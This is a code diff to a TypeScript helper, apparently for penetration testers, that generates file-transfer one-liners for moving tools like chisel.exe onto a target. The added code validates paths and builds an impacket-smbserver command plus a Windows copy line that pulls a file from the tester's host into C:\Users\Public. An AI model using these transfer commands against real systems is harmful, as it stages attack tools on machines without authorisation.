@@ -109,8 +109,21 @@ export const TRANSFER_PRESETS = [
   { id: "chisel-win", file: "chisel.exe" },
 ] as const;
 
+function plainAbsoluteDir(dir: string): string | null {
+  const trimmed = dir.trim().replace(/\/+$/, "");
+  if (!trimmed.startsWith("/") || trimmed.length > 240) return null;
+  if (!/^\/[A-Za-z0-9._/-]+$/.test(trimmed)) return null;
+  if (trimmed.split("/").some((part) => part === "." || part === "..")) return null;
+  return trimmed;
+}
+
 /** Every one-liner for the same file. The address is tun0. Nothing is started from here. */
-export function transferBundle(input: { host: string; port: string; file: string }): { lines: { label: string; command: string }[] } | { error: string } {
+export function transferBundle(input: {
+  host: string;
+  port: string;
+  file: string;
+  smb?: { dir: string; rel: string };
+}): { lines: { label: string; command: string }[] } | { error: string } {
   const labels: { label: string; os: TransferOs; client: TransferClient }[] = [
     { label: "curl", os: "linux", client: "curl" },
     { label: "wget", os: "linux", client: "wget" },
@@ -126,6 +139,23 @@ export function transferBundle(input: { host: string; port: string; file: string
   const host = input.host.trim();
   const named = safeRel(input.file);
   if (!named) return { error: "Pick a file in the uploads folder." };
+  if (input.smb) {
+    const share = safeRel(input.smb.rel);
+    const dir = plainAbsoluteDir(input.smb.dir);
+    if (!share || !dir) {
+      lines.push({
+        label: "smb",
+        command: "The custom folder needs a plain absolute path before this page will build an smbserver command.",
+      });
+    } else {
+      const winPath = share.rel.replaceAll("/", "\\");
+      lines.push({
+        label: "smb",
+        command: `cd ${dir} && impacket-smbserver desk . -smb2support\ncopy \\\\${host}\\desk\\${winPath} C:\\Users\\Public\\${share.base}`,
+      });
+    }
+    return { lines };
+  }
   const winPath = named.rel.replaceAll("/", "\\");
   lines.push({
     label: "smb",
